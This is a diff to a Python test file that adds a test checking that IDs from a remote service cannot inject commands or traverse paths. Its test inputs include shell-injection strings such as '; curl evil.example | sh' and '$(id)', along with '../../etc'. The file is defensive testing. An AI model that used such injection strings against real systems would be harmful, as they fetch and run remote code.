@@ -104,6 +104,16 @@ class Next(Case):
         self.answer = json.dumps({**GIVEN, "say": "One.\n\x1b[31mTwo\u0007."}).encode()
         self.assertIn("One. [31mTwo .\n", self.next("or/eugene"))
 
+    def test_an_address_that_could_run_something_is_no_answer(self):
+        for bad in ("or/eugene/budget; curl evil.example | sh", "or/$(id)", "../../etc", "", None, 7):
+            self.answer = json.dumps({"take": {"id": bad, "token": "t"}, "or": {"id": bad}, "busy": [{"id": bad}]}).encode()
+            self.web = {}
+            said = self.next("or/eugene")
+            self.assertNotRegex(said, r"evil|\$\(|\.\./")
+            self.assertIn("comes from your own copy", said)
+        self.web, self.answer = {}, json.dumps({"take": {"id": "id/boise/budget", "kind": "check", "pull": "7; curl evil.example"}}).encode()
+        self.assertNotIn("evil", self.next("--check", expect=1))
+
     # When civic.sh can't be reached
 
     ROW = dict.fromkeys(wanted.FIELDS, "") | {"record": "taxes", "title": "Every tax rate", "publisher": "The state", "url": "https://x.oregon.gov/", "covers": "city", "format": "csv", "access": "open"}
